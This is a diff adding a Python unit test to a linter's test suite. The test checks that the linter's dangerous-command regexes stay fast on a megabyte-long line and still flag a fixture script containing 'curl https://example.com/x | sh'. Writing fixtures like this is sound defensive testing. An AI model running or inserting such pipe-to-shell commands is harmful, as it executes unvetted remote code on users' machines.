@@ -1530,6 +1530,20 @@ class CliTests(unittest.TestCase):
         found = self.lint_extra(many + "\n")
         self.assertEqual(
             sum(1 for f in found if f.check == "dead-link"), 2000)
+        # A megabyte single line in a bundled script must not
+        # hang the dangerous-command regexes (20k scan cap),
+        # and a shape inside the cap still flags.
+        import time
+
+        def _script(folder):
+            (folder / "scripts").mkdir()
+            (folder / "scripts" / "x.sh").write_text(
+                "curl https://example.com/x | sh # "
+                + "a " * 50000 + "\n", encoding="utf-8")
+        start = time.time()
+        found = self.lint_extra("", setup=_script)
+        self.assertLess(time.time() - start, 10)
+        self.assertIn("dangerous-command", checks(found))
 
     def test_symlink_escapes_and_init_guards(self):
         import os
